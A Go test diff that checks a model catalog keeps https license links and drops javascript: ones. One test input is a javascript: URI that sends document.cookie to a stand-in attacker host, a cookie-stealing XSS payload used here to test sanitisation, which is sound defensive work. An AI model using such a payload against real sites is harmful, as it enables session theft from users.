@@ -1206,3 +1206,44 @@ models:
 	}, 15*time.Second, 100*time.Millisecond, "file-watch reload should emit an error record after invalid YAML is written")
 	assert.True(t, gotErr)
 }
+
+func TestYamlModelLicenseLinkURIValidation(t *testing.T) {
+	findProp := func(t *testing.T, record ModelProviderRecord, name string) *string {
+		t.Helper()
+		require.NotNil(t, record.Model)
+		properties := record.Model.GetProperties()
+		require.NotNil(t, properties)
+		for _, prop := range *properties {
+			if prop.Name == name {
+				return prop.StringValue
+			}
+		}
+		return nil
+	}
+
+	newModel := func(licenseLink string) *yamlModel {
+		return &yamlModel{
+			CatalogModel: model.CatalogModel{
+				Name:        "test-vendor/licensed-model",
+				LicenseLink: new(licenseLink),
+			},
+		}
+	}
+
+	t.Run("https license link is stored", func(t *testing.T) {
+		record := newModel("https://www.apache.org/licenses/LICENSE-2.0").ToModelProviderRecord()
+		require.Nil(t, record.Error)
+
+		value := findProp(t, record, "license_link")
+		require.NotNil(t, value)
+		assert.Equal(t, "https://www.apache.org/licenses/LICENSE-2.0", *value)
+	})
+
+	t.Run("javascript license link is dropped", func(t *testing.T) {
+		record := newModel("javascript:fetch('https://attacker.example/'+document.cookie)").ToModelProviderRecord()
+		require.Nil(t, record.Error)
+
+		assert.Nil(t, findProp(t, record, "license_link"),
+			"a javascript: license_link must not be served to clients as a link target")
+	})
+}
